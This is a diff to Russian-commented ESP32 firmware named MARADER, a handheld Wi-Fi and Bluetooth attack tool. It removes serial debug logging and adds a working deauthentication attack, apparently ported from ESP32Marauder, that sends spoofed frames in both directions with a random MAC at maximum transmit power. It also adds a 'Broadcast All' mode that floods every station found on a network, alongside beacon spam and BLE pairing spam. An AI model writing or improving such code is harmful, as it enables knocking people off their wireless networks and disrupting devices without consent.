@@ -150,7 +150,6 @@ NimBLEServer* pBLEServer = nullptr;
 NimBLEAdvertising* pBLEAdv = nullptr;
 bool bleInitialized = false;
 
-
 // === Random SSID generator: бытовой словарь ===
 const char* SSID_PREFIX[] = {
   "HOME", "WiFi", "Network", "Internet", "Connect", "Link", "Net", "Access",
@@ -207,10 +206,7 @@ bool deauthScanMode = false;   // true если скан запущен из м�
 
 // ============================ SETUP ============================
 void setup() {
-  Serial.begin(115200);
   delay(500);
-  Serial.println("\n=== MARADER v1.3 ===");
-
   tft.init();
   tft.setRotation(3);
   tft.fillScreen(TFT_BLACK);
@@ -227,12 +223,9 @@ void setup() {
   pinMode(ENC_SW, INPUT_PULLUP);
   encoder.attachFullQuad(ENC_CLK, ENC_DT);
   encoder.setCount(0);
-  Serial.printf("Encoder: CLK=%d DT=%d SW=%d\n", ENC_CLK, ENC_DT, ENC_SW);
-
   WiFi.mode(WIFI_OFF);
   randomSeed(esp_random());  // для рандомных BSSID
   drawMenu();
-  Serial.println("Ready");
 }
 
 // ============================ LOOP ============================
@@ -279,59 +272,6 @@ void loop() {
     case SCR_BLE_SPAM_MENU: handleBLESpamMenuNav(); break;
     case SCR_BLE_SPAM_RUN:  tickBLESpam(); break;
   }
-
-  // --- Serial CLI для отладки/автономного управления (только в debug-сборках) ---
-  #ifdef SERIAL_CLI
-  if (Serial.available()) {
-    String cmd = Serial.readStringUntil('\n');
-    cmd.trim();
-    if (cmd.length() == 0) return;
-    
-    Serial.printf("[CLI] cmd=%s screen=%d\n", cmd.c_str(), curScreen);
-    
-    // dscan — начать deauth scan
-    if (cmd == "dscan") {
-      startDeauthScan();
-    }
-    // dstat <idx> — показать список станций для сети idx
-    else if (cmd.startsWith("dstat ")) {
-      int idx = cmd.substring(5).toInt();
-      if (idx >= 0 && idx < apCount) openStationList(idx);
-    }
-    // deauth <staIdx> — запустить deauth на станцию staIdx
-    else if (cmd.startsWith("deauth ")) {
-      int staIdx = cmd.substring(7).toInt();
-      startDeauthOnStation(staIdx);
-    }
-    // stop — остановить всё
-    else if (cmd == "stop") {
-      if (deauthRunning) stopDeauth();
-      if (bleSpamRunning) stopBLESpam();
-      if (apRunning) { WiFi.softAPdisconnect(true); apRunning = false; }
-      curScreen = SCR_MENU;
-      drawMenu();
-    }
-    // blepair — запустить GATT Pair spam (type 6)
-    else if (cmd == "blepair") {
-      startBLESpam(6);
-    }
-    // blesc / blescan — BLE scan
-    else if (cmd == "blescan" || cmd == "blesc") {
-      startBLEScan();
-    }
-    // status — показать текущее состояние
-    else if (cmd == "status") {
-      Serial.printf("screen=%d deauthRun=%d packets=%d err=%d\n", 
-                    curScreen, deauthRunning, deauthPacketCount, deauthLastErr);
-      Serial.printf("bleSpamRun=%d type=%d packets=%d connects=%d\n",
-                    bleSpamRunning, bleSpamType, bleSpamPacketCount, bleConnectCount);
-      Serial.printf("apCount=%d stationCount=%d\n", apCount, deauthStationCount);
-    }
-    else {
-      Serial.println("[CLI] unknown cmd. Available: dscan, dstat <idx>, deauth <idx>, stop, blepair, blesc/blescan, status");
-    }
-  }
-  #endif
 
   delay(10);
 }
@@ -451,7 +391,6 @@ void handleBLESpamMenuNav() {
 
 // ============================ SELECT / BACK ============================
 void onSelect() {
-  Serial.printf("Select screen=%d idx=%d\n", curScreen, menuIdx);
   switch (curScreen) {
     case SCR_MENU:
       switch (menuIdx) {
@@ -489,7 +428,14 @@ void onSelect() {
       break;
     case SCR_DEAUTH_STATIONS:
       // OK на устройстве = запустить deauth на него
-      if (!scanInProgress) startDeauthOnStation(deauthSelectedStation);
+      // Если выбран последняя позиция (после всех станций) = broadcast
+      if (!scanInProgress) {
+        if (deauthSelectedStation >= deauthStationCount) {
+          startDeauthBroadcast();
+        } else {
+          startDeauthOnStation(deauthSelectedStation);
+        }
+      }
       break;
     case SCR_BLE_MENU:
       if (bleMenuSelection == 0) {
@@ -506,10 +452,8 @@ void onSelect() {
 }
 
 void onBack() {
-  Serial.println("Back");
   // Останавливаем фоновые процессы
   if (scanInProgress) { WiFi.scanDelete(); scanInProgress = false; }
-  if (apRunning) { WiFi.softAPdisconnect(true); apRunning = false; Serial.println("AP stopped"); }
   if (deauthRunning) { stopDeauth(); }
   if (bleSpamRunning) { stopBLESpam(); }
 
@@ -655,15 +599,11 @@ void startBLE() {
   WiFi.mode(WIFI_OFF);
   delay(100);
   
-  Serial.println("Initializing BLE...");
   bool initResult = NimBLEDevice::init("");
-  Serial.printf("NimBLEDevice::init() returned: %d\n", initResult);
   
   if (initResult) {
     bleInitialized = true;
-    Serial.println("BLE initialized successfully");
   } else {
-    Serial.println("BLE initialization FAILED");
   }
 }
 
@@ -674,7 +614,6 @@ void stopBLE() {
   pBLEScan = nullptr;
   pBLEServer = nullptr;
   pBLEAdv = nullptr;
-  Serial.println("BLE stopped");
 }
 
 // BLE Scan callback
@@ -707,12 +646,10 @@ class BLEScanCallbacks : public NimBLEScanCallbacks {
     memcpy(dev.payload, payload.data(), dev.payloadSize);
     
     bleDeviceCount++;
-    Serial.printf("BLE found: %s RSSI=%d payload=%d\n", dev.mac, dev.rssi, dev.payloadSize);
   }
   
   void onScanEnd(const NimBLEScanResults& results, int reason) override {
     bleScanActive = false;
-    Serial.printf("BLE scan complete: %d devices\n", results.getCount());
     drawBLEList();
   }
 };
@@ -725,13 +662,8 @@ class MARADERServerCallbacks : public NimBLEServerCallbacks {
   void onConnect(NimBLEServer* pServer, NimBLEConnInfo& connInfo) override {
     bleConnectCount++;
     bleLastConnect = millis();
-    Serial.printf("BLE CONNECT #%d from %s (handle=%d)\n",
-                  bleConnectCount,
-                  connInfo.getAddress().toString().c_str(),
-                  connInfo.getConnHandle());
   }
   void onDisconnect(NimBLEServer* pServer, NimBLEConnInfo& connInfo, int reason) override {
-    Serial.printf("BLE DISCONNECT reason=%d (total connects=%d)\n", reason, bleConnectCount);
     // Перезапускаем advertising после дисконнекта (как Marauder)
     if (bleSpamRunning && pBLEAdv) {
       pBLEAdv->start();
@@ -759,7 +691,6 @@ void startBLEScan() {
   curScreen = SCR_BLE_SCAN;
   drawBLEList();
   
-  Serial.printf("BLE scan started (%d sec)\n", bleScanDuration);
   // NimBLE 2.x: длительность в МИЛИСЕКУНДАХ (в 1.x были секунды)
   pBLEScan->start((uint32_t)bleScanDuration * 1000, false);
 }
@@ -1050,8 +981,6 @@ void startBLESpam(int type) {
   
   NimBLEDevice::setOwnAddrType(BLE_OWN_ADDR_RANDOM);
   NimBLEDevice::setOwnAddr(mac);
-  Serial.printf("BLE spam MAC set to: %02X:%02X:%02X:%02X:%02X:%02X\n", 
-                mac[0], mac[1], mac[2], mac[3], mac[4], mac[5]);
   
   if (!pBLEServer) {
     pBLEServer = NimBLEDevice::createServer();
@@ -1088,7 +1017,6 @@ void startBLESpam(int type) {
     NimBLEAdvertisementData scanResp;
     scanResp.addData(svcRaw, 4);
     pBLEAdv->setScanResponseData(scanResp);
-    Serial.printf("GATT Pair: connectable, name=%s uuid=%04X\n", gattNames[gIdx], gattUuids[gIdx]);
   } else {
     pBLEAdv->setMinInterval(0x20);
     pBLEAdv->setMaxInterval(0x20);
@@ -1108,7 +1036,6 @@ void startBLESpam(int type) {
   spr.drawString("HOLD=stop", 4, 72, 1);
   spr.pushSprite(0, 0);
   
-  Serial.printf("BLE spam started (type=%d, interval=%d ms)\n", type, bleSpamInterval);
   pBLEAdv->start();
 }
 
@@ -1118,7 +1045,6 @@ void stopBLESpam() {
   if (pBLEAdv) {
     pBLEAdv->stop();
   }
-  Serial.printf("BLE spam stopped: %d packets\n", bleSpamPacketCount);
 }
 
 void tickBLESpam() {
@@ -1177,7 +1103,6 @@ void openApMenu() {
 void editBeaconChannel() {
   // Циклическая смена канала энкодером прямо тут — упрощённо: OK циклится
   beaconChannel = (beaconChannel % 13) + 1;
-  Serial.printf("Beacon channel: %d\n", beaconChannel);
   drawSub();
 }
 void editBeaconCount() {
@@ -1194,7 +1119,6 @@ void editBeaconCount() {
   if (!found) optIdx = 1;
   optIdx = (optIdx + 1) % optCount;
   beaconCount = options[optIdx];
-  Serial.printf("Beacon count: %d\n", beaconCount);
   drawSub();
 }
 void editBeaconSSID() {
@@ -1203,7 +1127,6 @@ void editBeaconSSID() {
   static int pIdx = 0;
   pIdx = (pIdx + 1) % 5;
   strncpy(beaconSSID, presets[pIdx], 33);
-  Serial.printf("Beacon SSID: %s\n", beaconSSID);
   drawSub();
 }
 
@@ -1214,7 +1137,6 @@ void editBeaconInterval() {
   static int optIdx = 1;  // по умолчанию 5 мс
   optIdx = (optIdx + 1) % 5;
   beaconInterval = options[optIdx];
-  Serial.printf("Beacon interval: %d ms\n", beaconInterval);
   drawSub();
 }
 
@@ -1226,7 +1148,6 @@ void editBeaconPower() {
   optIdx = (optIdx + 1) % 4;
   beaconPower = options[optIdx];
   esp_wifi_set_max_tx_power(beaconPower * 4);  // драйвер хочет в 0.25 dBm units
-  Serial.printf("Beacon power: %d dBm\n", beaconPower);
   drawSub();
 }
 
@@ -1235,7 +1156,6 @@ void editApSSID() {
   static int pIdx = 0;
   pIdx = (pIdx + 1) % 3;
   strncpy(apSSID, presets[pIdx], 33);
-  Serial.printf("AP SSID: %s\n", apSSID);
   drawSub();
 }
 void editApPass() {
@@ -1243,13 +1163,11 @@ void editApPass() {
   static int pIdx = 0;
   pIdx = (pIdx + 1) % 3;
   strncpy(apPass, presets[pIdx], 64);
-  Serial.printf("AP Pass: %s\n", apPass);
   drawSub();
 }
 
 // === Показать IP ESP32 ===
 void showApIP() {
-  Serial.println("Showing AP IP...");
   spr.fillSprite(TFT_BLACK);
   spr.setTextColor(TFT_CYAN, TFT_BLACK);
   spr.drawString("AP Info", 2, 2, 1);
@@ -1277,7 +1195,6 @@ void showApIP() {
 void genApPassword() {
   String newPass = generateRandomPassword(10);
   newPass.toCharArray(apPass, sizeof(apPass));
-  Serial.printf("Generated password: %s\n", apPass);
   
   spr.fillSprite(TFT_BLACK);
   spr.setTextColor(TFT_CYAN, TFT_BLACK);
@@ -1291,7 +1208,6 @@ void genApPassword() {
   drawSub();
 }
 
-
 // ============================ BEACON SPAM ============================
 // Реальная реализация: сырой 802.11 beacon кадр через esp_wifi_80211_tx.
 // VERIFIED: esp_wifi_80211_tx есть в esp_wifi.h core 2.0.17 (line 1021).
@@ -1299,7 +1215,6 @@ void genApPassword() {
 // esp_wifi_set_channel (line 615). Работает как тест-стенд.
 
 void startBeaconSpam() {
-  Serial.println("Beacon spam: building frames");
   curScreen = SCR_BEACON_RUN;
   wifiSelected = 0;
   wifiScrollOffset = 0;
@@ -1344,7 +1259,6 @@ void startBeaconSpam() {
     
     ssidList[uniqueCount] = newSSID;
     uniqueCount++;
-    Serial.printf("Generated SSID[%d]: %s\n", uniqueCount - 1, newSSID.c_str());
   }
   targets = uniqueCount;  // обновляем количество реальных точек
   
@@ -1393,7 +1307,6 @@ void startBeaconSpam() {
   sprintf(done, "Done: %d sent", sent);
   spr.drawString(done, 4, 56, 1);
   spr.pushSprite(0, 0);
-  Serial.printf("Beacon done: %d/%d\n", sent, targets);
 }
 
 // Минимальный валидный beacon frame (128 bytes типовой)
@@ -1465,7 +1378,6 @@ bool sendBeacon(const char* ssid, uint8_t channel) {
   esp_err_t err = esp_wifi_80211_tx(WIFI_IF_STA, frame, idx, true);
   
   if (err != ESP_OK) {
-    Serial.printf("Beacon TX failed: %d (SSID=%s ch=%d)\n", err, ssid, channel);
   }
   
   return err == ESP_OK;
@@ -1473,7 +1385,6 @@ bool sendBeacon(const char* ssid, uint8_t channel) {
 
 // ============================ CREATE AP ============================
 void startCreateAP() {
-  Serial.println("Creating AP...");
   curScreen = SCR_AP_RUN;
 
   spr.fillSprite(TFT_BLACK);
@@ -1502,8 +1413,6 @@ void startCreateAP() {
   spr.pushSprite(0, 0);
 
   apRunning = ok;
-  Serial.printf("AP %s: %s ch=%d IP=%s\n", ok ? "up" : "fail", apSSID, 1,
-                ok ? WiFi.softAPIP().toString().c_str() : "-");
 }
 
 // ============================ DEAUTH ============================
@@ -1550,8 +1459,6 @@ static void snifferCb(void* buf, wifi_promiscuous_pkt_type_t type) {
     snprintf(deauthStations[deauthStationCount].lastSeen, sizeof(deauthStations[0].lastSeen), "t=%lus",
              (millis() - deauthStartTime) / 1000);
     deauthStationCount++;
-    Serial.printf("Station found: %02X:%02X:%02X:%02X:%02X:%02X (total=%d)\n",
-                  addr2[0], addr2[1], addr2[2], addr2[3], addr2[4], addr2[5], deauthStationCount);
   }
 }
 
@@ -1567,7 +1474,6 @@ void startSniffing(uint8_t channel) {
   esp_wifi_set_channel(channel, WIFI_SECOND_CHAN_NONE);
   esp_wifi_set_promiscuous(true);
   snifferEnabled = true;
-  Serial.printf("Sniffing on channel %d\n", channel);
 }
 
 void stopSniffing() {
@@ -1575,7 +1481,6 @@ void stopSniffing() {
   esp_wifi_set_promiscuous(false);
   esp_wifi_set_promiscuous_rx_cb(NULL);
   snifferEnabled = false;
-  Serial.println("Sniffing stopped");
 }
 
 // Отправка одного deauth кадра: directed (AP→station)
@@ -1592,35 +1497,52 @@ static const uint8_t DEAUTH_TPL[] = {
 };
 
 void sendDeauthPacket(const uint8_t* targetMac, const uint8_t* apBssid, uint8_t channel) {
-  uint8_t f[26];
-  memcpy(f, DEAUTH_TPL, sizeof f);
-  // Addr1 (DA) = целевая станция, Addr2 (SA) = BSSID точки, Addr3 = BSSID
-  memcpy(f + 4,  targetMac, 6);
-  memcpy(f + 10, apBssid, 6);
-  memcpy(f + 16, apBssid, 6);
-
-  // ВАЖНО: канал выставляется ОДИН раз при старте сессии (в startDeauthOnStation),
-  // не на каждом пакете — esp_wifi_set_channel во время TX ломает передачу.
-  // en_sys_seq=false: свой sequence (как в Marauder), драйвер НЕ перезаписывает.
-  // Sequence control: байт[22] = seq_num & 0xFF, байт[23] = (fragment<<4)|(seq_num>>8)
-  // Инкрементим seq_num, fragment=0 (байт[23] = 0x00)
-  static uint16_t seq_num = 0;
-  seq_num = (seq_num + 1) & 0x0FFF;  // 12-битный счётчик
-  f[22] = seq_num & 0xFF;
-  f[23] = (seq_num >> 8) & 0x0F;     // fragment=0, только младшие 4 бита seq_num
-
-  // Marauder шлёт ТРИПЛЕТАМИ (3 кадра подряд) для надёжности
-  // en_sys_seq=false — не даём драйверу менять sequence
-  for (int burst = 0; burst < 3; burst++) {
-    esp_err_t err = esp_wifi_80211_tx(WIFI_IF_STA, f, 26, false);
+  // === PORT ИЗ ESP32MARAUDER (WiFiScan.cpp:10004) ===
+  // Marauder использует WIFI_IF_AP, не WIFI_IF_STA!
+  // Отправляет 6 пакетов: 3 AP→STA + 3 STA→AP
+  // en_sys_seq=false — свой sequence (в AP-режиме работает)
+  
+  uint8_t frame[26];
+  memcpy(frame, DEAUTH_TPL, sizeof frame);
+  
+  // === Пакет 1-3: AP→STA (deauth от точки к клиенту) ===
+  frame[4] = targetMac[0]; frame[5] = targetMac[1]; frame[6] = targetMac[2];
+  frame[7] = targetMac[3]; frame[8] = targetMac[4]; frame[9] = targetMac[5];
+  frame[10] = apBssid[0]; frame[11] = apBssid[1]; frame[12] = apBssid[2];
+  frame[13] = apBssid[3]; frame[14] = apBssid[4]; frame[15] = apBssid[5];
+  frame[16] = apBssid[0]; frame[17] = apBssid[1]; frame[18] = apBssid[2];
+  frame[19] = apBssid[3]; frame[20] = apBssid[4]; frame[21] = apBssid[5];
+  
+  // Marauder: changeChannel перед каждой отправкой
+  esp_wifi_set_channel(channel, WIFI_SECOND_CHAN_NONE);
+  delay(1);
+  
+  for (int i = 0; i < 3; i++) {
+    esp_err_t err = esp_wifi_80211_tx(WIFI_IF_AP, frame, sizeof(frame), false);
     if (err != ESP_OK) {
       deauthLastErr = (int)err;
-      // Печатаем каждые 100 пакетов, чтобы не заспамить serial
       static int errCount = 0;
       errCount++;
       if (errCount % 100 == 1) {
-        Serial.printf("Deauth TX err=%d (count=%d)\n", (int)err, errCount);
       }
+    } else {
+      deauthPacketCount++;
+      deauthLastErr = 0;
+    }
+  }
+  
+  // === Пакет 4-6: STA→AP (deauth от клиента к точке) ===
+  frame[4] = apBssid[0]; frame[5] = apBssid[1]; frame[6] = apBssid[2];
+  frame[7] = apBssid[3]; frame[8] = apBssid[4]; frame[9] = apBssid[5];
+  frame[10] = targetMac[0]; frame[11] = targetMac[1]; frame[12] = targetMac[2];
+  frame[13] = targetMac[3]; frame[14] = targetMac[4]; frame[15] = targetMac[5];
+  frame[16] = targetMac[0]; frame[17] = targetMac[1]; frame[18] = targetMac[2];
+  frame[19] = targetMac[3]; frame[20] = targetMac[4]; frame[21] = targetMac[5];
+  
+  for (int i = 0; i < 3; i++) {
+    esp_err_t err = esp_wifi_80211_tx(WIFI_IF_AP, frame, sizeof(frame), false);
+    if (err != ESP_OK) {
+      deauthLastErr = (int)err;
     } else {
       deauthPacketCount++;
       deauthLastErr = 0;
@@ -1629,17 +1551,62 @@ void sendDeauthPacket(const uint8_t* targetMac, const uint8_t* apBssid, uint8_t 
 }
 
 // Запуск deauth-сессии на конкретную станцию
-int deauthCurrentTarget = -1;   // индекс целёвой станции в deauthStations[]
+int deauthCurrentTarget = -1;   // индекс целевой станции в deauthStations[]
+bool deauthBroadcastMode = false; // true = атака на все станции
 
 void startDeauthOnStation(int stationIdx) {
   if (stationIdx < 0 || stationIdx >= deauthStationCount) return;
   if (!deauthStations[stationIdx].valid) return;
 
   stopSniffing();  // больше не слушаем, передаём
+  deauthBroadcastMode = false;
 
-  // Выставляем канал целевой точки ОДИН раз (не на каждом пакете!)
+  // === PORT ИЗ ESP32MARAUDER (WiFiScan.cpp:3077-3120) ===
+  // Marauder для деаут-атаки:
+  // 1. esp_wifi_init(&cfg) — переинициализация
+  // 2. esp_wifi_set_storage(WIFI_STORAGE_RAM)
+  // 3. esp_wifi_set_mode(WIFI_MODE_AP) — AP режим!
+  // 4. esp_wifi_set_config(WIFI_IF_AP, &ap_config) — скрытая AP
+  // 5. esp_wifi_start()
+  // 6. setMac() — рандомный MAC
+  // 7. changeChannel(channel) — на канал цели
+  // 8. esp_wifi_set_promiscuous(true)
+  // 9. esp_wifi_set_max_tx_power(82) — максимальная мощность!
+
+  // Останавливаем текущий WiFi
+  esp_wifi_stop();
+  delay(50);
+
+  // Переинициализируем в AP-режиме
+  wifi_config_t ap_config = {};
+  ap_config.ap.ssid_hidden = 1;
+  ap_config.ap.beacon_interval = 10000;
+  ap_config.ap.ssid_len = 0;
+
+  esp_wifi_set_storage(WIFI_STORAGE_RAM);
+  esp_wifi_set_mode(WIFI_MODE_AP);
+  esp_wifi_set_config(WIFI_IF_AP, &ap_config);
+  esp_wifi_start();
+  delay(50);
+
+  // Рандомный MAC (как Marauder setMac())
+  uint8_t mac[6];
+  esp_wifi_get_mac(WIFI_IF_AP, mac);
+  mac[0] = (mac[0] & 0xFC) | (esp_random() & 0x03);  // local administered
+  mac[1] = esp_random() & 0xFF;
+  mac[2] = esp_random() & 0xFF;
+  mac[3] = esp_random() & 0xFF;
+  mac[4] = esp_random() & 0xFF;
+  mac[5] = esp_random() & 0xFF;
+  esp_wifi_set_mac(WIFI_IF_AP, mac);
+
+  // Канал цели
   esp_wifi_set_channel(deauthTargetChannel, WIFI_SECOND_CHAN_NONE);
   delay(5);
+
+  // Promiscuous + максимальная мощность
+  esp_wifi_set_promiscuous(true);
+  esp_wifi_set_max_tx_power(82);  // ~20 dBm, как Marauder
 
   deauthCurrentTarget = stationIdx;
   deauthRunning = true;
@@ -1666,17 +1633,80 @@ void startDeauthOnStation(int stationIdx) {
   spr.drawString("HOLD=stop", 4, 72, 1);
   spr.pushSprite(0, 0);
 
-  Serial.printf("Deauth started on %s ch=%d\n", macStr, deauthTargetChannel);
+}
+
+// Broadcast deauth: атака на ВСЕ станции сразу
+void startDeauthBroadcast() {
+  if (deauthStationCount == 0) return;
+
+  stopSniffing();
+  deauthBroadcastMode = true;
+
+  // Та же инициализация, что и для directed deauth
+  esp_wifi_stop();
+  delay(50);
+
+  wifi_config_t ap_config = {};
+  ap_config.ap.ssid_hidden = 1;
+  ap_config.ap.beacon_interval = 10000;
+  ap_config.ap.ssid_len = 0;
+
+  esp_wifi_set_storage(WIFI_STORAGE_RAM);
+  esp_wifi_set_mode(WIFI_MODE_AP);
+  esp_wifi_set_config(WIFI_IF_AP, &ap_config);
+  esp_wifi_start();
+  delay(50);
+
+  uint8_t mac[6];
+  esp_wifi_get_mac(WIFI_IF_AP, mac);
+  mac[0] = (mac[0] & 0xFC) | (esp_random() & 0x03);
+  mac[1] = esp_random() & 0xFF;
+  mac[2] = esp_random() & 0xFF;
+  mac[3] = esp_random() & 0xFF;
+  mac[4] = esp_random() & 0xFF;
+  mac[5] = esp_random() & 0xFF;
+  esp_wifi_set_mac(WIFI_IF_AP, mac);
+
+  esp_wifi_set_channel(deauthTargetChannel, WIFI_SECOND_CHAN_NONE);
+  delay(5);
+
+  esp_wifi_set_promiscuous(true);
+  esp_wifi_set_max_tx_power(82);
+
+  deauthCurrentTarget = -1;  // broadcast mode
+  deauthRunning = true;
+  deauthStartTime = millis();
+  deauthLastPacket = 0;
+  deauthPacketCount = 0;
+  deauthLastErr = 0;
+  curScreen = SCR_DEAUTH_RUN;
+
+  spr.fillSprite(TFT_BLACK);
+  spr.setTextColor(TFT_RED, TFT_BLACK);
+  spr.drawString("BROADCAST DEAUTH", 2, 2, 1);
+  spr.setTextColor(TFT_WHITE, TFT_BLACK);
+  spr.drawString("All stations:", 4, 20, 1);
+  char countStr[16];
+  snprintf(countStr, sizeof countStr, "%d targets", deauthStationCount);
+  spr.drawString(countStr, 4, 32, 1);
+  spr.setTextColor(TFT_YELLOW, TFT_BLACK);
+  spr.drawString("Flooding deauth...", 4, 48, 1);
+  spr.setTextColor(TFT_DARKGREY, TFT_BLACK);
+  spr.drawString("HOLD=stop", 4, 72, 1);
+  spr.pushSprite(0, 0);
 }
 
 void stopDeauth() {
   if (!deauthRunning) return;
   deauthRunning = false;
   deauthCurrentTarget = -1;
-  stopSniffing();
-  WiFi.mode(WIFI_OFF);
-  Serial.printf("Deauth stopped: %d packets in %lus\n",
-                deauthPacketCount, (millis() - deauthStartTime) / 1000);
+  
+  // Возвращаем WiFi в исходное состояние (как было до атаки)
+  esp_wifi_stop();
+  delay(50);
+  esp_wifi_set_mode(WIFI_MODE_STA);
+  esp_wifi_start();
+  delay(50);
 }
 
 // Вызывается из loop() когда curScreen == SCR_DEAUTH_RUN
@@ -1686,13 +1716,24 @@ void tickDeauth() {
   if (millis() - deauthLastPacket < DEAUTH_PERIOD_MS) return;
   deauthLastPacket = millis();
 
-  if (deauthCurrentTarget < 0 || deauthCurrentTarget >= deauthStationCount) {
-    stopDeauth();
-    return;
+  // Broadcast mode: атакуем все станции по очереди
+  if (deauthBroadcastMode) {
+    static int broadcastIdx = 0;
+    if (broadcastIdx >= deauthStationCount) {
+      broadcastIdx = 0;  // цикл по кругу
+    }
+    if (deauthStations[broadcastIdx].valid) {
+      sendDeauthPacket(deauthStations[broadcastIdx].mac, deauthTargetBssid, deauthTargetChannel);
+    }
+    broadcastIdx++;
+  } else {
+    // Directed mode: атакуем одну станцию
+    if (deauthCurrentTarget < 0 || deauthCurrentTarget >= deauthStationCount) {
+      stopDeauth();
+      return;
+    }
+    sendDeauthPacket(deauthStations[deauthCurrentTarget].mac, deauthTargetBssid, deauthTargetChannel);
   }
-
-  // Directed deauth: от имени AP на станцию
-  sendDeauthPacket(deauthStations[deauthCurrentTarget].mac, deauthTargetBssid, deauthTargetChannel);
 
   // Обновляем экран раз в 500 мс
   static unsigned long lastDraw = 0;
@@ -1721,7 +1762,8 @@ void handleStationNav() {
   if (encStep != lastStationStep) {
     int delta = encStep - lastStationStep;
     lastStationStep = encStep;
-    deauthSelectedStation = constrain(deauthSelectedStation + delta, 0, deauthStationCount - 1);
+    // +1 для опции "Broadcast All" в конце списка
+    deauthSelectedStation = constrain(deauthSelectedStation + delta, 0, deauthStationCount);
     drawStationList();
   }
 }
@@ -1746,7 +1788,8 @@ void drawStationList() {
   }
 
   const int TOP = 14, STEP = 9, VISIBLE = 6;
-  // Прокрутка
+  // Прокрутка (учитываем +1 для "Broadcast All")
+  int totalItems = deauthStationCount + 1;
   if (deauthSelectedStation >= VISIBLE) {
     deauthStationScroll = deauthSelectedStation - VISIBLE + 1;
   } else {
@@ -1755,26 +1798,39 @@ void drawStationList() {
 
   for (int i = 0; i < VISIBLE; i++) {
     int idx = deauthStationScroll + i;
-    if (idx >= deauthStationCount) break;
+    if (idx >= totalItems) break;
     int y = TOP + i * STEP;
-    if (idx == deauthSelectedStation) {
-      spr.fillRect(0, y - 1, 160, 9, TFT_WHITE);
-      spr.setTextColor(TFT_BLACK, TFT_WHITE);
+    
+    // Последняя позиция = "Broadcast All"
+    if (idx >= deauthStationCount) {
+      if (idx == deauthSelectedStation) {
+        spr.fillRect(0, y - 1, 160, 9, TFT_RED);
+        spr.setTextColor(TFT_WHITE, TFT_RED);
+      } else {
+        spr.setTextColor(TFT_RED, TFT_BLACK);
+      }
+      spr.drawString(">> BROADCAST ALL <<", 4, y, 1);
     } else {
-      spr.setTextColor(TFT_WHITE, TFT_BLACK);
+      // Обычная станция
+      if (idx == deauthSelectedStation) {
+        spr.fillRect(0, y - 1, 160, 9, TFT_WHITE);
+        spr.setTextColor(TFT_BLACK, TFT_WHITE);
+      } else {
+        spr.setTextColor(TFT_WHITE, TFT_BLACK);
+      }
+      char macStr[20];
+      snprintf(macStr, sizeof macStr, "%02X:%02X:%02X:%02X:%02X:%02X",
+               deauthStations[idx].mac[0], deauthStations[idx].mac[1],
+               deauthStations[idx].mac[2], deauthStations[idx].mac[3],
+               deauthStations[idx].mac[4], deauthStations[idx].mac[5]);
+      spr.drawString(macStr, 4, y, 1);
     }
-    char macStr[20];
-    snprintf(macStr, sizeof macStr, "%02X:%02X:%02X:%02X:%02X:%02X",
-             deauthStations[idx].mac[0], deauthStations[idx].mac[1],
-             deauthStations[idx].mac[2], deauthStations[idx].mac[3],
-             deauthStations[idx].mac[4], deauthStations[idx].mac[5]);
-    spr.drawString(macStr, 4, y, 1);
   }
 
-  if (deauthStationCount > VISIBLE) {
+  if (totalItems > VISIBLE) {
     spr.setTextColor(TFT_DARKGREY, TFT_BLACK);
     char info[12];
-    snprintf(info, sizeof info, "%d/%d", deauthSelectedStation + 1, deauthStationCount);
+    snprintf(info, sizeof info, "%d/%d", deauthSelectedStation + 1, totalItems);
     spr.drawString(info, 128, 2, 1);
   }
 
@@ -1807,12 +1863,10 @@ void openStationList(int netIdx) {
 
   curScreen = SCR_DEAUTH_STATIONS;
   drawStationList();
-  Serial.printf("Open station list for net %d: ch=%d\n", netIdx, deauthTargetChannel);
 }
 
 // Запуск deauth-сканирования из главного меню
 void startDeauthScan() {
-  Serial.println("Deauth: starting scan...");
   deauthScanMode = true;
   scanInProgress = true;
   scanStart = millis();
@@ -1824,7 +1878,6 @@ void startDeauthScan() {
   WiFi.disconnect();
   delay(100);
   WiFi.scanNetworks(true, true);
-  Serial.println("Deauth scan started");
 
   spr.fillSprite(TFT_BLACK);
   spr.setTextColor(TFT_CYAN, TFT_BLACK);
@@ -1838,7 +1891,6 @@ void startDeauthScan() {
 
 // ============================ WIFI SCAN ============================
 void startWifiScan() {
-  Serial.println("Starting WiFi scan...");
   curScreen = SCR_WIFI_SCAN;
   deauthScanMode = false;   // сброс: обычный скан
   scanInProgress = true;
@@ -1852,7 +1904,6 @@ void startWifiScan() {
   wifiSelected = 0;
   wifiScrollOffset = 0;
   WiFi.scanNetworks(true, true);
-  Serial.println("Scan started");
 
   spr.fillSprite(TFT_BLACK);
   spr.setTextColor(TFT_CYAN, TFT_BLACK);
@@ -1890,11 +1941,9 @@ void handleWifiScan() {
   }
   WiFi.scanDelete();
   scanInProgress = false;
-  Serial.printf("Scan done: %d networks\n", n);
   if (deauthScanMode) drawWifiResults();   // заголовок отрисует сам
   else drawWifiResults();
 }
-
 
 void drawWifiResults() {
   spr.fillSprite(TFT_BLACK);
